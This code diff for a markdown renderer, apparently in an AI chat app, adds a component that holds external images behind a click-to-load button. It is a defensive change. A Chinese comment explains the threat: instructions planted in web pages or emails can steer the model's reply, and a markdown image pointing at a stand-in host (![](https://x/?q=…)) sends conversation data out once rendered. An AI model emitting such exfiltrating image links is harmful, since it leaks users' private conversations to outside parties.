@@ -40,9 +40,7 @@ const components: Components = {
   table: ({ children }) => (
     <div className="md-table"><table>{children}</table></div>
   ),
-  img: ({ src, alt }) => (
-    typeof src === "string" ? <img src={src} alt={alt ?? ""} loading="lazy" referrerPolicy="no-referrer" /> : null
-  ),
+  img: ({ src, alt }) => (typeof src === "string" ? <MdImage src={src} alt={alt ?? ""} /> : null),
   // 代码块：```围起来的（无论有没有语言、几行）。直接取子元素 <code> 的 class 和内容
   pre: ({ children }) => {
     const el = (Array.isArray(children) ? children[0] : children) as ReactElement<{ className?: string; children?: ReactNode }>;
@@ -52,6 +50,23 @@ const components: Components = {
   },
   code: ({ children }) => <code className="md-inline-code">{children}</code>,
 };
+
+/// 站内图片直接显示；外站图片点一下才加载。回复里的内容可能被网页、邮件里的指令左右，
+/// 外站图片地址能把对话内容带出去（![](https://x/?q=…) 一显示就发出请求）
+function MdImage({ src, alt }: { src: string; alt: string }) {
+  const [show, setShow] = useState(false);
+  let host = "";
+  try {
+    const u = new URL(src, location.href);
+    if (u.origin !== location.origin && u.protocol !== "data:" && u.protocol !== "blob:") host = u.hostname;
+  } catch { return null; }
+  if (!host || show) return <img src={src} alt={alt} loading="lazy" referrerPolicy="no-referrer" />;
+  return (
+    <button type="button" className="md-image-blocked" onClick={() => setShow(true)} title={src}>
+      {t("加载外部图片")}{alt ? `「${alt}」` : ""} · {host}
+    </button>
+  );
+}
 
 function CodeBlock({ code, lang }: { code: string; lang?: string }) {
   const [html, setHtml] = useState<string | null>(() => cachedHighlight(code, lang));
